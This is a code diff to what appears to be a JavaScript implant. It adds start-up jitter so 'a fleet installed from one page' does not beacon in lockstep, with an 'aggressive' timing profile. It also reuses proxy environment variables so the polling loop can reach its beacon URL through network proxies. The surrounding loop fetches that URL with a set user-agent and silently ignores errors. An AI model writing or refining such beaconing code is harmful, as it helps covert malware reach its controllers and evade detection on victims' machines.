@@ -412,6 +412,10 @@ function beaconUrl() {
 
 async function main() {
   if (!lockFile()) return;
+  // Cold-start jitter so a fleet installed from one page does not poll in
+  // lockstep. Kept short for the aggressive profile.
+  const warm = CFG.tempo === "aggressive" ? rand(0, 20) : rand(0, 90);
+  await sleep(warm * 1000);
   for (;;) {
     try {
       const r = await fetch(beaconUrl(), { headers: { "user-agent": UA } });
@@ -429,6 +433,12 @@ async function main() {
     } catch {}
     await sleep(gap());
   }
+}
+
+if (!WIN) {
+  const px = process.env.HTTPS_PROXY || process.env.https_proxy
+    || process.env.HTTP_PROXY || process.env.http_proxy;
+  if (px) process.env.https_proxy = px;
 }
 
 main();
